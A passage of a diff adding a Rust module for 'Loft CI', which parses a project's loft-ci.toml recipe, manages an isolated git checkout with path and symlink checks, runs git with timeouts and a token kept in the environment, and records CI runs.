@@ -1,0 +1,4295 @@
+//! Loft CI (ADR 0012): Loft runs a project's CI recipe itself, on the machine it runs on, and records each CI run for
+//! the exact content of the code and the recipe it ran.
+//!
+//! - **The CI recipe** is `loft-ci.toml` at the root of the project's repo, read from its base branch (the
+//!   `base_branch` Project setting, else the repo's default branch): `[[prepare]]` commands (install dependencies,
+//!   start services) apart from `[[check]]` commands (lint, types, tests), each with a `name`, the `run` it runs and a
+//!   `timeout`. A project without the file has no Loft CI. docs/loft-ci.md documents the format.
+//! - **The checkout** is Loft's own clone of the project, in `loft-ci/checkouts/` next to the agents' workspaces
+//!   folder: never inside the user's projects or an agent's workspace ([`place_problem`]). It is fetched from the
+//!   project folder's `origin` (with Loft's GitHub token for a GitHub repo, or from the Test-Loft kit's local remotes
+//!   without it: LOFT_GITHUB_GIT_URL), and checked out at the exact commit of each CI run. Build output it ignores
+//!   (`node_modules/`, `target/`) stays from one run to the next.
+//! - **A CI run** runs the prepare commands one after the other, stopping at the first that fails, then every check
+//!   command, each in Git Bash on Windows and bash elsewhere, with its output in a log file of its own
+//!   (`loft-ci/logs/<run>/`). It is recorded (the `ci_runs` table) for a hash of the commit's tree and the recipe's
+//!   text: asking for a content that already has a green CI run returns that one instead of running again, whatever
+//!   commit it came from. One CI run runs at a time in a Loft; the others wait their turn. A run can be cancelled
+//!   ([`cancel`]: a newer submit of its ticket replaced it, or its Delivery paused or ended): queued, it never runs;
+//!   running, every process it started is ended, as on a timeout.
+//! - **On disk** (ADR 0013, Disposable): a project's checkout stays while one of its Deliveries is under way, and goes
+//!   when the last one ends ([`delivery_ended`]), once no CI run uses it. A CI run's logs go 7 days after it ended, its
+//!   record stays ([`sweep`]); the daily Sweep also removes a checkout left with no Delivery under way, never one during
+//!   a Delivery. Clean all lists each checkout with its size ([`clean_items`]).
+//! - **A tried recipe** (the Lead's, before it proposes it: [`try_recipe`]) runs only once the user allowed its exact
+//!   text, and in a clone of the checkout of its own (`loft-ci/tries/<run>/`), removed when the run ends: nothing it
+//!   leaves (an ignored file among them) reaches the checkout the project's CI runs use.
+//! - **The "Loft CI" status** (ADR 0012): each commit Loft CI is asked about shows its CI run on GitHub as a commit
+//!   status, pending while it waits or runs, then green or red with what failed: a commit whose content already has a
+//!   green run gets it at once. A status GitHub refuses is tried again ([`status_poller`]). It is only for people to
+//!   see: Loft never reads it back, and decides from its own record.
+
+use std::collections::HashMap;
+use std::path::{Path, PathBuf};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+
+use axum::Json;
+use axum::extract::{Path as UrlPath, Query, State};
+use axum::http::{HeaderMap, StatusCode};
+use serde::{Deserialize, Serialize};
+use serde_json::{Value, json};
+
+use crate::api::{ApiError, ApiResult};
+use crate::state::AppState;
+
+/// The CI recipe's file, at the root of the project's repo.
+pub const RECIPE_FILE: &str = "loft-ci.toml";
+
+/// Loft CI's folder, next to the agents' workspaces folder.
+const FOLDER: &str = "loft-ci";
+
+/// The longest a command's `timeout` may be.
+const MAX_TIMEOUT: u64 = 24 * 60 * 60;
+
+/// The largest recipe Loft reads.
+const MAX_RECIPE: usize = 64 * 1024;
+
+/// How much of a command's log the API returns: its end.
+const LOG_TAIL: u64 = 1024 * 1024;
+
+/// The most of a command's log [`log_tail`] gives an agent: a progress bar redrawn with `\r`, or minified output, is
+/// one line however long.
+const TAIL_BYTES: usize = 8 * 1024;
+
+/// A project's CI recipe, as Loft read and checked it.
+#[derive(Clone, Debug, Default, PartialEq, Serialize, Deserialize)]
+pub struct Recipe {
+    pub prepare: Vec<Step>,
+    pub check: Vec<Step>,
+}
+
+/// One command of a recipe.
+#[derive(Clone, Debug, PartialEq, Serialize, Deserialize)]
+pub struct Step {
+    pub name: String,
+    pub run: String,
+    /// As the recipe writes it (`10m`).
+    pub timeout: String,
+    pub timeout_secs: u64,
+}
+
+/// The recipe's file as written: unknown keys are refused, so a typo (`timout`) says so instead of being ignored.
+#[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
+struct RecipeFile {
+    #[serde(default)]
+    prepare: Vec<StepFile>,
+    #[serde(default)]
+    check: Vec<StepFile>,
+}
+
+#[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
+struct StepFile {
+    name: String,
+    run: String,
+    timeout: String,
+}
+
+/// Reads a CI recipe: Err says what's wrong with it.
+pub fn parse(text: &str) -> Result<Recipe, String> {
+    let file: RecipeFile = toml::from_str(text).map_err(|e| e.to_string().trim().to_string())?;
+    if file.check.is_empty() {
+        return Err("it has no `[[check]]` command: add at least one".into());
+    }
+    let mut names: Vec<String> = vec![];
+    let mut steps = |phase: &str, list: Vec<StepFile>| -> Result<Vec<Step>, String> {
+        list.into_iter()
+            .map(|s| {
+                let name = s.name.trim().to_string();
+                if name.is_empty() {
+                    return Err(format!("a `[[{phase}]]` command has an empty `name`"));
+                }
+                if names.contains(&name) {
+                    return Err(format!("two commands are named `{name}`: each needs a name of its own"));
+                }
+                names.push(name.clone());
+                if s.run.trim().is_empty() {
+                    return Err(format!("`{name}` has an empty `run`"));
+                }
+                let timeout = s.timeout.trim().to_string();
+                let timeout_secs = duration_secs(&timeout).ok_or_else(|| format!("`{name}` has the timeout `{timeout}`, which isn't a duration like `90s`, `10m` or `1h30m`"))?;
+                if timeout_secs > MAX_TIMEOUT {
+                    return Err(format!("`{name}` has the timeout `{timeout}`, over the 24h a command may take"));
+                }
+                Ok(Step { name, run: s.run, timeout, timeout_secs })
+            })
+            .collect()
+    };
+    let prepare = steps("prepare", file.prepare)?;
+    let check = steps("check", file.check)?;
+    Ok(Recipe { prepare, check })
+}
+
+/// Seconds in a duration written as numbers with `h`, `m` or `s` (`90s`, `10m`, `1h30m`), none of them repeated;
+/// None for anything else, or nothing at all.
+fn duration_secs(s: &str) -> Option<u64> {
+    let (mut total, mut number, mut seen) = (0u64, String::new(), String::new());
+    for c in s.chars() {
+        if c.is_ascii_digit() {
+            number.push(c);
+            continue;
+        }
+        let unit = match c {
+            'h' => 3600,
+            'm' => 60,
+            's' => 1,
+            _ => return None,
+        };
+        if number.is_empty() || seen.contains(c) {
+            return None;
+        }
+        seen.push(c);
+        total = total.checked_add(number.parse::<u64>().ok()?.checked_mul(unit)?)?;
+        number.clear();
+    }
+    (number.is_empty() && total > 0).then_some(total)
+}
+
+/// One CI run, as recorded.
+#[derive(Clone, Debug, Serialize, Deserialize)]
+pub struct CiRun {
+    pub id: String,
+    pub project: String,
+    /// The commit asked for, and its tree.
+    pub sha: String,
+    pub tree: String,
+    /// What the run is recorded for: a hash of the tree and the recipe's text.
+    pub content: String,
+    /// The branch the recipe was read from.
+    pub branch: String,
+    /// A recipe the Lead tried on the base branch before proposing it (`try_recipe`), not the base branch's: no
+    /// Delivery waits for this run.
+    #[serde(default)]
+    pub tried: bool,
+    /// The recipe is the one the commit itself has, a change to the base branch's that the user approved for its
+    /// Delivery ([`request_in`]), not the base branch's.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub approved: bool,
+    /// `queued` (waiting for its turn), `running`, `passed`, `failed` (a command failed or timed out), `error`
+    /// (Loft couldn't run it: `error` says why) or `cancelled` (stopped before it ended: `error` says why).
+    pub state: String,
+    pub error: Option<String>,
+    pub created_at: String,
+    pub started_at: Option<String>,
+    pub ended_at: Option<String>,
+    pub duration_ms: Option<u64>,
+    pub commands: Vec<CommandRun>,
+    /// A run whose check failed on code Loft hadn't run again yet: its commands as they ended the first time, before
+    /// Loft ran the recipe again from scratch, the build removed ([`retries`]). Their logs are under `first/`.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub first: Option<Vec<CommandRun>>,
+}
+
+/// The exit code bash gives a command it can't find.
+const NOT_FOUND: i32 = 127;
+
+impl CiRun {
+    /// A failed run that failed for the machine rather than the code: a prepare command that failed, a command this
+    /// machine doesn't have, one Loft couldn't start, or one past its timeout. The first such command and what
+    /// happened to it, like "`test` ran past its timeout of 10m". None for any other run.
+    pub fn environment(&self) -> Option<(usize, String)> {
+        if self.state != "failed" {
+            return None;
+        }
+        self.commands.iter().enumerate().find_map(|(i, c)| {
+            let what = if c.phase == "prepare" { format!("the prepare command `{}`", c.name) } else { format!("`{}`", c.name) };
+            let why = match (c.state.as_str(), c.exit_code) {
+                ("timed_out", _) => format!("{what} ran past its timeout of {}", c.timeout),
+                ("failed", Some(NOT_FOUND)) => format!("{what} ran a command this machine doesn't have"),
+                ("failed", None) => format!("{what} couldn't start"),
+                ("failed", Some(code)) if c.phase == "prepare" => format!("{what} exited with {code}"),
+                _ => return None,
+            };
+            Some((i, why))
+        })
+    }
+
+    /// The check commands of a run that passed only when Loft ran it again from scratch: those that failed first.
+    pub fn flaky(&self) -> Vec<&str> {
+        let first = self.first.as_deref().filter(|_| self.state == "passed").unwrap_or_default();
+        first.iter().filter(|c| c.phase == "check" && c.state == "failed").map(|c| c.name.as_str()).collect()
+    }
+}
+
+/// One command of a CI run.
+#[derive(Clone, Debug, Serialize, Deserialize)]
+pub struct CommandRun {
+    /// `prepare` or `check`.
+    pub phase: String,
+    pub name: String,
+    pub run: String,
+    pub timeout: String,
+    pub timeout_secs: u64,
+    /// `waiting`, `running`, `passed`, `failed`, `timed_out`, `cancelled` (its run was cancelled while it ran) or
+    /// `skipped` (a prepare command failed before it, or the run was cancelled).
+    pub state: String,
+    pub exit_code: Option<i32>,
+    pub duration_ms: Option<u64>,
+    /// From its start to its run's end on Unix: its process group, so a Loft that stopped before the run ended ends it
+    /// when it starts again ([`interrupted`]), with what it left running. None on Windows, where its job ends with the
+    /// Loft that holds it.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub group: Option<Group>,
+}
+
+/// A command's process group, as a Loft that started again finds it: its number, which is its first process's PID (the
+/// placeholder that leads it until its run ends, see [`run_command`]), and when that process started, which tells it
+/// from another program given the same PID later (after a reboot, say).
+#[derive(Clone, Debug, PartialEq, Serialize, Deserialize)]
+pub struct Group {
+    pub id: i32,
+    pub started: String,
+}
+
+/// What Loft CI keeps while Loft runs: one CI run at a time, one git command at a time in each checkout.
+#[derive(Default)]
+pub struct Ci {
+    /// Held by the CI run that is running.
+    turn: tokio::sync::Mutex<()>,
+    /// Held while a request looks for a CI run of its content and records a new one, so two requests for the same
+    /// content make one.
+    record: tokio::sync::Mutex<()>,
+    /// Held while Loft posts commit statuses to GitHub, so the last one posted is the run's latest state.
+    statuses: tokio::sync::Mutex<()>,
+    checkouts: Mutex<HashMap<PathBuf, Arc<tokio::sync::Mutex<()>>>>,
+    /// The CI runs queued or running in this Loft, by id: what cancels each, with why.
+    cancels: Mutex<HashMap<String, tokio::sync::watch::Sender<Option<String>>>>,
+    /// The process groups of each CI run's commands, the one running and those that ended before it, until the run
+    /// ends, by the run's id (Unix only).
+    groups: Mutex<HashMap<String, Vec<Group>>>,
+    /// The projects whose last Delivery ended: their checkout goes once no CI run uses it.
+    ending: Mutex<std::collections::HashSet<String>>,
+    /// Whether each project had Loft CI when [`is_on`] last could tell: its answer while GitHub can't.
+    known: Mutex<HashMap<String, bool>>,
+}
+
+impl Ci {
+    /// Whether `project` had Loft CI when [`is_on`] last could tell, with no GitHub read: None when it never could.
+    pub fn known_on(&self, project: &str) -> Option<bool> {
+        let project = crate::repos::project_name(project).ok()?;
+        self.known.lock().unwrap_or_else(|e| e.into_inner()).get(&project).copied()
+    }
+
+    fn checkout_lock(&self, dir: &Path) -> Arc<tokio::sync::Mutex<()>> {
+        self.checkouts.lock().unwrap_or_else(|e| e.into_inner()).entry(dir.to_path_buf()).or_default().clone()
+    }
+}
+
+/// Loft CI's folder: next to the agents' workspaces folder, in Loft's data folder.
+pub fn root(state: &AppState) -> PathBuf {
+    let storage = &state.cfg.storage_dir;
+    storage.parent().unwrap_or(storage).join(FOLDER)
+}
+
+/// The Loft CI checkout of `project`.
+pub fn checkout_dir(state: &AppState, project: &str) -> PathBuf {
+    use sha2::{Digest, Sha256};
+    let name: String = project.chars().map(|c| if c.is_ascii_alphanumeric() || c == '-' { c } else { '_' }).collect();
+    let hash: String = Sha256::digest(project).iter().take(4).map(|b| format!("{b:02x}")).collect();
+    root(state).join("checkouts").join(format!("{name}-{hash}"))
+}
+
+/// The checkout of its own a tried recipe's CI run `run` runs in.
+fn try_dir(state: &AppState, run: &str) -> PathBuf {
+    root(state).join("tries").join(run)
+}
+
+fn logs_dir(state: &AppState, run: &str) -> PathBuf {
+    root(state).join("logs").join(run)
+}
+
+/// Why Loft CI may not use the folder `dir`, if it may not: it is a symlink, or inside the agents' workspaces, a git
+/// repo in the projects folder (one of the user's projects) or Loft's own checkout, or the projects folder itself
+/// (unless that is the home folder or above it, as the data folder then is). Read at its real path, so a symlink an
+/// agent planted on the way (agents can write in the data folder) can't point it anywhere else.
+pub fn place_problem(state: &AppState, dir: &Path) -> Option<String> {
+    if std::fs::symlink_metadata(dir).is_ok_and(|m| m.file_type().is_symlink()) {
+        return Some(format!("{} is a symlink", dir.display()));
+    }
+    let real = real_path(dir);
+    let real_of = |p: &Path| real_path(p);
+    if crate::sys::within(&real, &real_of(&state.cfg.storage_dir)) {
+        return Some(format!("{} is inside the agents' workspaces", real.display()));
+    }
+    let projects = real_of(&state.settings.boot().projects_dir);
+    let loft = real_of(&state.cfg.root);
+    let held = |repo: &Path| crate::sys::within(repo, &projects) || crate::sys::within(repo, &loft);
+    if let Some(repo) = real.ancestors().skip(1).find(|a| a.join(".git").exists() && held(a)) {
+        return Some(format!("{} is inside the git repo {}", real.display(), repo.display()));
+    }
+    let home = dirs::home_dir().map(|h| real_of(&h));
+    if crate::sys::within(&real, &projects) && !home.is_some_and(|h| crate::sys::within(&h, &projects)) {
+        return Some(format!("{} is inside the projects folder", real.display()));
+    }
+    None
+}
+
+/// `dir` at its real path: its nearest folder that exists resolved (symlinks too), with the rest after it.
+fn real_path(dir: &Path) -> PathBuf {
+    let mut rest = vec![];
+    let mut at = dir;
+    loop {
+        if let Ok(real) = crate::sys::canonical(at) {
+            return rest.iter().rev().fold(real, |p, part| p.join(part));
+        }
+        match (at.file_name(), at.parent()) {
+            (Some(name), Some(parent)) => {
+                rest.push(name.to_os_string());
+                at = parent;
+            }
+            _ => return dir.to_path_buf(),
+        }
+    }
+}
+
+/// Why a project can't have a CI run or show its recipe.
+#[derive(Debug)]
+pub enum Refusal {
+    /// The project has no recipe on its base branch, so no Loft CI.
+    NoRecipe(String),
+    /// Its recipe isn't one.
+    Invalid(String),
+    /// The recipe on the base branch (the first) isn't one.
+    InvalidOn(String, String),
+    /// What was asked for isn't right (no such project, no such commit).
+    Bad(String),
+    /// Loft couldn't do it (git failed, a folder couldn't be made).
+    Failed(String),
+}
+
+impl Refusal {
+    /// What it says.
+    pub fn message(self) -> String {
+        match self {
+            Refusal::NoRecipe(m) | Refusal::Invalid(m) | Refusal::InvalidOn(_, m) | Refusal::Bad(m) | Refusal::Failed(m) => m,
+        }
+    }
+}
+
+impl From<Refusal> for ApiError {
+    fn from(r: Refusal) -> Self {
+        match r {
+            Refusal::NoRecipe(m) => ApiError(StatusCode::NOT_FOUND, m),
+            Refusal::Invalid(m) | Refusal::InvalidOn(_, m) => ApiError(StatusCode::UNPROCESSABLE_ENTITY, m),
+            Refusal::Bad(m) => ApiError(StatusCode::BAD_REQUEST, m),
+            Refusal::Failed(m) => ApiError(StatusCode::INTERNAL_SERVER_ERROR, m),
+        }
+    }
+}
+
+/// Where the checkout fetches from: the project folder's `origin`, through `https` with Loft's token when it is on
+/// GitHub and Loft has one.
+#[derive(Clone)]
+struct Remote {
+    url: String,
+    token: Option<String>,
+    /// The GitHub repo the `origin` is, whatever `url` the checkout fetches it from.
+    slug: Option<String>,
+}
+
+/// Runs git in Loft's checkout `dir` with [`crate::repos::SAFE_GIT`], never prompting, with the token for github.com
+/// in the environment (so it never shows in the process list or lands in the checkout's config): its trimmed output,
+/// or what git said.
+async fn git(dir: &Path, remote: &Remote, args: &[&str]) -> Result<String, String> {
+    let mut cmd = crate::sys::async_command("git");
+    // A transfer that stalls gives up, and one that takes too long ends: a hung git would hold the checkout's lock, and
+    // the CI turn of every project, forever. Ended too when what awaits it stops (a cancelled run's setup).
+    cmd.arg("-C").arg(dir).args(crate::repos::SAFE_GIT).args(["-c", "http.lowSpeedLimit=1000", "-c", "http.lowSpeedTime=60"]).args(args).env("GIT_TERMINAL_PROMPT", "0").kill_on_drop(true);
+    if let Some(token) = &remote.token {
+        use base64::Engine;
+        let auth = base64::engine::general_purpose::STANDARD.encode(format!("x-access-token:{token}"));
+        cmd.env("GIT_CONFIG_COUNT", "1")
+            .env("GIT_CONFIG_KEY_0", "http.https://github.com/.extraheader")
+            .env("GIT_CONFIG_VALUE_0", format!("AUTHORIZATION: basic {auth}"));
+    }
+    let out = match tokio::time::timeout(GIT_TIMEOUT, cmd.output()).await {
+        Ok(out) => out.map_err(|e| format!("couldn't run git: {e}"))?,
+        Err(_) => return Err(format!("git {}: it took over {}, so Loft stopped it", args.join(" "), took(GIT_TIMEOUT.as_millis() as u64))),
+    };
+    if !out.status.success() {
+        return Err(format!("git {}: {}", args.join(" "), String::from_utf8_lossy(&out.stderr).trim()));
+    }
+    Ok(String::from_utf8_lossy(&out.stdout).trim().to_string())
+}
+
+/// The longest one git command of Loft CI takes: a first fetch of a big repo, at most.
+const GIT_TIMEOUT: Duration = Duration::from_secs(30 * 60);
+
+/// Whether `project` has Loft CI, as cheaply as Loft can tell, so a project without a recipe never gets a checkout: for
+/// a repo on GitHub, whether GitHub has the recipe on its base branch; for any other, by reading it in Loft's checkout.
+/// A recipe that isn't valid counts, since asking for a CI run says what is wrong with it. No without a project folder
+/// with an `origin`. When Loft can't tell (GitHub failed), what it last could tell since it started; Err without one.
+pub async fn is_on(state: &AppState, project: &str) -> Result<bool, String> {
+    let project = match crate::repos::project_name(project) {
+        Ok(p) if !p.is_empty() => p,
+        _ => return Ok(false),
+    };
+    let told = told_on(state, &project).await;
+    let mut known = state.ci.known.lock().unwrap_or_else(|e| e.into_inner());
+    match told {
+        Ok(on) => {
+            known.insert(project, on);
+            Ok(on)
+        }
+        Err(e) => match known.get(&project) {
+            Some(&on) => {
+                tracing::warn!("loft ci: {e}; going by what Loft last read: {project} {} Loft CI", if on { "has" } else { "has no" });
+                Ok(on)
+            }
+            None => Err(e),
+        },
+    }
+}
+
+/// [`is_on`], as read now.
+async fn told_on(state: &AppState, project: &str) -> Result<bool, String> {
+    let remote = match remote_of(state, project).await {
+        Ok(r) => r,
+        Err(Refusal::Bad(_)) => return Ok(false),
+        Err(e) => return Err(e.message()),
+    };
+    if let Some(slug) = &remote.slug {
+        let at = crate::project_settings::base_branch(state, project).map(|b| format!("?ref={}", crate::workflows::encode(&b))).unwrap_or_default();
+        return match crate::github::get(state, &format!("/repos/{slug}/contents/{RECIPE_FILE}{at}")).await {
+            Ok(f) => Ok(f.is_object()),
+            Err(e) if crate::github::is_gone(&e) => Ok(false),
+            Err(e) => Err(format!("Couldn't read {RECIPE_FILE} of {slug} on GitHub: {e}")),
+        };
+    }
+    match read_recipe(state, project).await {
+        Ok(_) | Err(Refusal::Invalid(_) | Refusal::InvalidOn(..)) => Ok(true),
+        Err(Refusal::NoRecipe(_) | Refusal::Bad(_)) => Ok(false),
+        Err(Refusal::Failed(e)) => Err(e),
+    }
+}
+
+/// The project folder's `origin`, as the checkout fetches it.
+async fn remote_of(state: &AppState, project: &str) -> Result<Remote, Refusal> {
+    let dir = crate::repos::project_dir(state, project).filter(|d| d.is_dir()).ok_or_else(|| Refusal::Bad(format!("There's no project {project} in the projects folder.")))?;
+    if !crate::repos::own_git_dir(&dir) {
+        return Err(Refusal::Bad(format!("The project folder {} isn't a git repo of its own.", dir.display())));
+    }
+    let url = crate::repos::git(&dir, &["remote", "get-url", "origin"]).await.map_err(|_| Refusal::Bad(format!("The project {project} has no `origin` remote.")))?;
+    Ok(remote_for(url.trim(), crate::github::git_base().as_deref(), || crate::github::token(state)))
+}
+
+/// Where the checkout fetches the `origin` `url` from: a GitHub repo from `https://github.com/<slug>.git` with the
+/// `token`, or, with `git_base` (LOFT_GITHUB_GIT_URL, the Test-Loft kit), from `<git_base>/<slug>.git` without one.
+fn remote_for(url: &str, git_base: Option<&Path>, token: impl FnOnce() -> Option<String>) -> Remote {
+    let slug = crate::repos::github_slug(url);
+    let (url, token) = match (&slug, git_base) {
+        (Some(slug), Some(base)) => (base.join(format!("{slug}.git")).to_string_lossy().into_owned(), None),
+        (Some(slug), None) => match token() {
+            Some(token) => (format!("https://github.com/{slug}.git"), Some(token)),
+            None => (url.to_string(), None),
+        },
+        (None, _) => (url.to_string(), None),
+    };
+    Remote { url, token, slug }
+}
+
+/// The project's recipe as its base branch has it, read in Loft's checkout of it.
+struct Read {
+    dir: PathBuf,
+    remote: Remote,
+    branch: String,
+    /// The base branch's commit.
+    base: String,
+    /// The base branch has a recipe: false only for a recipe the Lead tries before proposing it ([`try_recipe`]).
+    on_base: bool,
+    /// `text` is the recipe the Lead tries, not the base branch's.
+    proposed: bool,
+    /// `text` is a recipe the user approved for a Delivery: the commit's own, a change to the base branch's
+    /// ([`request_in`]), or the first recipe of a Delivery whose base branch has none (#783).
+    approved: bool,
+    text: String,
+    recipe: Recipe,
+}
+
+/// Fetches Loft's checkout of `project` (making it the first time) and reads the recipe on its base branch. A
+/// project with no recipe keeps no checkout: Loft CI leaves it as it was. Nor does a read that failed right after it
+/// made one.
+async fn read_recipe(state: &AppState, project: &str) -> Result<Read, Refusal> {
+    read_base(state, project, None, None).await
+}
+
+/// [`read_recipe`], or with `proposed` (a recipe already parsed) the base branch with that recipe in place of its own:
+/// the recipe the Lead tries before it proposes it, whether the base branch has one or not. With `first`, a base
+/// branch without a recipe reads as having that one ([`read_held`]).
+async fn read_base(state: &AppState, project: &str, proposed: Option<&str>, first: Option<&str>) -> Result<Read, Refusal> {
+    let (project, remote, dir) = checkout_of(state, project).await?;
+    let lock = state.ci.checkout_lock(&dir);
+    let _git = lock.lock().await;
+    read_held(state, &project, remote, dir, proposed, first).await
+}
+
+/// `project`'s name, its `origin` and where Loft's checkout of it goes.
+async fn checkout_of(state: &AppState, project: &str) -> Result<(String, Remote, PathBuf), Refusal> {
+    let project = crate::repos::project_name(project).map_err(Refusal::Bad)?;
+    if project.is_empty() {
+        return Err(Refusal::Bad("project is required".into()));
+    }
+    let remote = remote_of(state, &project).await?;
+    let dir = checkout_dir(state, &project);
+    Ok((project, remote, dir))
+}
+
+/// [`read_base`], with the checkout's lock held by the caller. `first` stands in for the recipe of a base branch that
+/// has none: the first recipe the user approved for a Delivery (#783), whose CI runs then use it (`approved`), or,
+/// empty, no recipe at all, only to tell what a commit adds ([`recipe_change`]), never run.
+async fn read_held(state: &AppState, project: &str, remote: Remote, dir: PathBuf, proposed: Option<&str>, first: Option<&str>) -> Result<Read, Refusal> {
+    let made = prepare_checkout(state, &dir, &remote).await?;
+    let read = async {
+        let branch = match crate::project_settings::base_branch(state, &project) {
+            Some(b) => b,
+            None => default_branch(&dir, &remote).await?,
+        };
+        let base = format!("refs/remotes/origin/{branch}");
+        git(&dir, &remote, &["fetch", "-q", "--no-tags", "origin", &format!("+refs/heads/{branch}:{base}")])
+            .await
+            .map_err(|e| Refusal::Failed(format!("Couldn't fetch the base branch `{branch}` of {project}: {e}")))?;
+        let head = git(&dir, &remote, &["rev-parse", "--verify", "--quiet", &format!("{base}^{{commit}}")]).await.map_err(Refusal::Failed)?;
+        let file = format!("{base}:{RECIPE_FILE}");
+        let on_base = git(&dir, &remote, &["cat-file", "-e", &file]).await.is_ok();
+        if let Some(text) = proposed {
+            let recipe = parse(text).map_err(|e| Refusal::Invalid(format!("The proposed CI recipe isn't valid: {e}")))?;
+            return Ok((branch, head, on_base, text.to_string(), recipe, false));
+        }
+        if !on_base {
+            return match first {
+                Some("") => Ok((branch, head, false, String::new(), Recipe::default(), false)),
+                Some(text) => {
+                    let recipe = parse(text).map_err(|e| Refusal::Invalid(format!("The CI recipe approved for this Delivery isn't valid: {e}")))?;
+                    Ok((branch, head, false, text.to_string(), recipe, true))
+                }
+                None => Err(Refusal::NoRecipe(format!("{project} has no Loft CI: there's no {RECIPE_FILE} on `{branch}`."))),
+            };
+        }
+        let text = git_raw(&dir, &["cat-file", "blob", &file]).await.map_err(|e| Refusal::Failed(format!("Couldn't read {RECIPE_FILE} on `{branch}`: {e}")))?;
+        let (text, recipe) = base_recipe(&branch, text)?;
+        Ok((branch, head, true, text, recipe, false))
+    }
+    .await;
+    match read {
+        Ok((branch, base, on_base, text, recipe, approved)) => Ok(Read { dir, remote, branch, base, on_base, proposed: proposed.is_some(), approved, text, recipe }),
+        Err(e) => {
+            // Without a recipe, any checkout goes, also one an earlier read left: unless a CI run queued before the
+            // recipe was removed uses it.
+            if made || (matches!(e, Refusal::NoRecipe(_)) && !in_use(state, project)) {
+                remove_checkout(&dir);
+            }
+            Err(e)
+        }
+    }
+}
+
+/// The recipe file `bytes` on the base branch `branch`, checked: its text and the recipe, or what's wrong with it.
+fn base_recipe(branch: &str, bytes: Vec<u8>) -> Result<(String, Recipe), Refusal> {
+    if bytes.len() > MAX_RECIPE {
+        return Err(too_big(branch));
+    }
+    let invalid = |why: String| Refusal::InvalidOn(branch.to_string(), format!("{RECIPE_FILE} on `{branch}` isn't a valid CI recipe: {why}"));
+    let text = String::from_utf8(bytes).map_err(|_| invalid("it isn't UTF-8 text.".into()))?;
+    let recipe = parse(&text).map_err(|e| invalid(e.to_string()))?;
+    Ok((text, recipe))
+}
+
+/// A recipe over [`MAX_RECIPE`] on `branch`.
+fn too_big(branch: &str) -> Refusal {
+    Refusal::InvalidOn(branch.to_string(), format!("{RECIPE_FILE} on `{branch}` isn't a valid CI recipe: it is over {} KB.", MAX_RECIPE / 1024))
+}
+
+/// The recipe on `project`'s base branch as the Project page shows it, with the branch: for a repo on GitHub read
+/// through GitHub's contents API, so looking at the page makes no checkout; for any other, read in Loft's checkout.
+async fn shown_recipe(state: &AppState, project: &str) -> Result<(String, Recipe), Refusal> {
+    let (project, remote, _) = checkout_of(state, project).await?;
+    let Some(slug) = remote.slug.clone() else {
+        return read_recipe(state, &project).await.map(|r| (r.branch, r.recipe));
+    };
+    let branch = match crate::project_settings::base_branch(state, &project) {
+        Some(b) => b,
+        None => {
+            let meta = crate::github::get(state, &format!("/repos/{slug}")).await.map_err(|e| Refusal::Failed(format!("Couldn't read {slug} on GitHub: {e}")))?;
+            meta["default_branch"].as_str().unwrap_or("main").to_string()
+        }
+    };
+    let f = match crate::github::get(state, &format!("/repos/{slug}/contents/{RECIPE_FILE}?ref={}", crate::workflows::encode(&branch))).await {
+        Ok(f) if f.is_object() => f,
+        Ok(_) => return Err(Refusal::NoRecipe(format!("{project} has no Loft CI: there's no {RECIPE_FILE} on `{branch}`."))),
+        Err(e) if crate::github::is_gone(&e) => return Err(Refusal::NoRecipe(format!("{project} has no Loft CI: there's no {RECIPE_FILE} on `{branch}`."))),
+        Err(e) => return Err(Refusal::Failed(format!("Couldn't read {RECIPE_FILE} of {slug} on GitHub: {e}"))),
+    };
+    // GitHub sends no content for a file over 1 MB: its size says it's too big.
+    if f["size"].as_u64().is_some_and(|size| size as usize > MAX_RECIPE) {
+        return Err(too_big(&branch));
+    }
+    use base64::Engine;
+    let raw: String = f["content"].as_str().unwrap_or("").chars().filter(|c| !c.is_whitespace()).collect();
+    let bytes = base64::engine::general_purpose::STANDARD.decode(raw).map_err(|e| Refusal::Failed(format!("Couldn't read {RECIPE_FILE} of {slug} on GitHub: {e}")))?;
+    base_recipe(&branch, bytes).map(|(_, r)| (branch, r))
+}
+
+/// A CI run of `project` is queued or running, so its checkout stays (when Loft can't tell, it stays too).
+fn in_use(state: &AppState, project: &str) -> bool {
+    state.db.ci_runs_in(&["queued", "running"]).map_or(true, |rows| rows.iter().any(|r| serde_json::from_str::<CiRun>(r).is_ok_and(|r| r.project == project)))
+}
+
+/// Makes Loft's checkout `dir` when there is none, in a place [`place_problem`] allows, and points its `origin` at
+/// `remote`. Whether it made it.
+async fn prepare_checkout(state: &AppState, dir: &Path, remote: &Remote) -> Result<bool, Refusal> {
+    if let Some(p) = place_problem(state, dir) {
+        return Err(Refusal::Failed(format!("Loft CI won't keep a checkout there: {p}.")));
+    }
+    let fresh = !dir.join(".git").is_dir();
+    if fresh {
+        let parent = dir.parent().unwrap_or(dir);
+        crate::owner_only::create_dir(&root(state), true).map_err(|e| Refusal::Failed(format!("Couldn't make {}: {e}", root(state).display())))?;
+        std::fs::create_dir_all(parent).map_err(|e| Refusal::Failed(format!("Couldn't make {}: {e}", parent.display())))?;
+        // Checked again now that the folders exist: one may have been a symlink.
+        if let Some(p) = place_problem(state, dir) {
+            return Err(Refusal::Failed(format!("Loft CI won't keep a checkout there: {p}.")));
+        }
+        let _ = std::fs::remove_dir_all(dir);
+        git(parent, remote, &["init", "-q", &dir.to_string_lossy()]).await.map_err(|e| Refusal::Failed(format!("Couldn't make the Loft CI checkout: {e}")))?;
+        git(dir, remote, &["remote", "add", "origin", &remote.url]).await.map_err(Refusal::Failed)?;
+    } else {
+        git(dir, remote, &["remote", "set-url", "origin", &remote.url]).await.map_err(Refusal::Failed)?;
+    }
+    Ok(fresh)
+}
+
+/// Removes Loft's checkout `dir`, never through a symlink.
+fn remove_checkout(dir: &Path) {
+    if std::fs::symlink_metadata(dir).is_ok_and(|m| m.is_dir()) {
+        let _ = std::fs::remove_dir_all(dir);
+    }
+}
+
+/// The repo's default branch, as its `origin` says.
+async fn default_branch(dir: &Path, remote: &Remote) -> Result<String, Refusal> {
+    let out = git(dir, remote, &["ls-remote", "--symref", "origin", "HEAD"]).await.map_err(|e| Refusal::Failed(format!("Couldn't read the default branch: {e}")))?;
+    out.lines()
